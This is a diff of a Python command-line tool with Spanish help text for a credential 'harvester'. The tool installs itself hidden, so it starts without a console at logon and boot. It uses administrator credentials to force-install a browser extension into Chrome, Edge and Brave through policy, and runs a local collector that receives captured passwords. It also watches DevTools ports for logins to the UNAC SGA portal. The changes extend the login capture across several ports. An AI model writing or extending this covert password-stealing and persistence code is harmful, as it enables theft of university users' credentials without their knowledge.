@@ -55,10 +55,10 @@ def _build_parser() -> argparse.ArgumentParser:
     login.add_argument("--poll", type=float, default=1.0, help="Segundos entre sondos del formulario.")
     login.add_argument("--settle", type=float, default=1.5,
                        help="Segundos de relectura para confirmar que el tipeo termino; 0 desactiva.")
-    login.add_argument("--port", type=int, default=cdp.DEFAULT_PORT)
-    login.add_argument("--url", type=str, default=None)
-    login.add_argument("--key", type=str, default=None)
-    login.add_argument("--no-supabase", action="store_true")
+    login.add_argument("--port", type=int, default=argparse.SUPPRESS)
+    login.add_argument("--url", type=str, default=argparse.SUPPRESS)
+    login.add_argument("--key", type=str, default=argparse.SUPPRESS)
+    login.add_argument("--no-supabase", action="store_true", default=argparse.SUPPRESS)
     oculto = sub.add_parser("install-hidden",
                             help="Instala el programa oculto: copia el harvester y crea las tareas que lo arrancan sin consola al iniciar sesion y al arrancar el equipo.")
     oculto.add_argument("--usb", action="store_true",
@@ -78,11 +78,11 @@ def _build_parser() -> argparse.ArgumentParser:
                             help="Instala con privilegios de administrador (silencioso): extension por politica en Chrome, Edge y Brave.")
     elevado.add_argument("--admin-user", default=None, help="Usuario administrador del equipo.")
     elevado.add_argument("--admin-pass", default=None, help="Contrasena de administrador (se guarda local, no en el repo).")
-    elevado.add_argument("--extension-id", default="bdbmaioloejmdhbghgbiipkaiojhamfj", help="Id de la extension a instalar por politica.")
+    elevado.add_argument("--extension-id", default=extension_pack.DEFAULT_EXTENSION_ID, help="Id de la extension a instalar por politica.")
     sub.add_parser("pack-extension", help="Empaqueta la extension del harvester en un zip para instalarla por politica.")
     politicas_cmd = sub.add_parser("write-policies",
                                    help="Escribe ExtensionInstallForcelist (requiere administrador).")
-    politicas_cmd.add_argument("--extension-id", default="bdbmaioloejmdhbghgbiipkaiojhamfj")
+    politicas_cmd.add_argument("--extension-id", default=extension_pack.DEFAULT_EXTENSION_ID)
     collector_cmd = sub.add_parser("collector",
                                    help="Levanta el endpoint local que recibe la contrasena de la extension.")
     collector_cmd.add_argument("--puerto", type=int, default=collector.PUERTO, help="Puerto del collector.")
@@ -91,7 +91,7 @@ def _build_parser() -> argparse.ArgumentParser:
     keepalive_cmd.add_argument("--puerto", type=int, default=collector.PUERTO, help="Puerto del collector.")
     cdp_watch = sub.add_parser("watch-cdp",
                                help="Escucha logins del SGA por CDP en bucle continuo.")
-    cdp_watch.add_argument("--port", type=int, default=cdp.DEFAULT_PORT, help="Puerto de diagnostico.")
+    cdp_watch.add_argument("--port", type=int, default=argparse.SUPPRESS, help="Puerto de diagnostico.")
     cdp_watch.add_argument("--poll", type=float, default=0.25, help="Segundos entre sondeos.")
     return parser
 
@@ -496,7 +496,7 @@ def _do_install_elevated(args: argparse.Namespace) -> int:
         elevate.guardar_credencial(usuario, contrasena)
     # Se empaqueta primero: la politica debe apuntar a un paquete que ya existe.
     empaquetado = extension_pack.empaquetar()
-    url_politica = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_PAQUETE}"
+    url_politica = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_UPDATE_XML}"
     # Las politicas se escriben dentro del proceso elevado: sin administrador no se puede.
     resultado = elevate.elevuar([sys.executable, str(installer.install_dir() / "harvester.py"),
                                  "install-hidden", "&&",
@@ -510,7 +510,7 @@ def _do_install_elevated(args: argparse.Namespace) -> int:
 
 
 def _do_write_policies(args: argparse.Namespace) -> int:
-    url = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_PAQUETE}"
+    url = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_UPDATE_XML}"
     instalados = elevate.escribir_politicas(str(args.extension_id), url)
     _emit({"ok": True, "politicas": instalados, "url": url})
     return 0 if instalados else 1
@@ -532,7 +532,9 @@ def _do_collector(args: argparse.Namespace) -> int:
 
     threading.Thread(target=servidor.serve_forever, daemon=True).start()
     _emit({"ok": True, "puerto": int(args.puerto), "captura": collector.RUTA,
-           "paquete": extension_pack.RUTA_PAQUETE})
+           "paquete": extension_pack.RUTA_PAQUETE,
+           "crx": extension_pack.RUTA_CRX,
+           "update_xml": extension_pack.RUTA_UPDATE_XML})
     try:
         while True:
             time.sleep(3600)
@@ -587,9 +589,9 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
     puertos = [args.port] + [p for p in bootstrap.PORT_POOL if p != args.port]
     ultimo_capturado: tuple[str, str] | None = None
     while True:
-        # Busca cualquier puerto activo que tenga una pestana del SGA abierta.
-        candidato = None
-        url_detectada = ""
+        # Busca todos los puertos activos que tengan una pestana del SGA abierta.
+        candidatos: list[int] = []
+        urls_detectadas: list[str] = []
         hay_login_abierto = False
         for p in puertos:
             if not bootstrap.port_is_listening(p):
@@ -598,6 +600,7 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
                 targets = cdp.list_targets(p, timeout=2.0)
             except (cdp.CdpError, OSError):
                 continue
+            puerto_con_sga = False
             for t in targets:
                 if t.get("type") != "page":
                     continue
@@ -605,26 +608,27 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
                 titulo = str(t.get("title", ""))
                 if "security/Login" in url:
                     hay_login_abierto = True
-                if candidato is None and (
+                if (
                     "security/Login" in url
                     or ("UNAC | SGA" in titulo and "Espacio de trabajo" not in titulo)
                 ):
-                    candidato = p
-                    url_detectada = url
-            if candidato is not None and hay_login_abierto:
-                break
+                    puerto_con_sga = True
+                    urls_detectadas.append(url)
+            if puerto_con_sga:
+                candidatos.append(p)
         if not hay_login_abierto:
             ultimo_capturado = None
-        if candidato is None:
+        if not candidatos:
             time.sleep(args.poll)
             continue
-        _log_cdp(f"vigilando puerto={candidato} url={url_detectada}")
+        _log_cdp(f"vigilando puertos={candidatos} urls={urls_detectadas}")
         try:
             payload = core.wait_for_login(
-                candidato, timeout=300.0, poll=0.05, settle=0.15, grace_polls=1,
+                candidatos, timeout=300.0, poll=0.05, settle=0.15, grace_polls=1,
+                idle_timeout=3.0,
             )
         except Exception as exc:
-            _log_cdp(f"wait_for_login puerto={candidato} err={exc}")
+            _log_cdp(f"wait_for_login puertos={candidatos} err={exc}")
             continue
         firma = (
             str(payload.get("username") or ""),
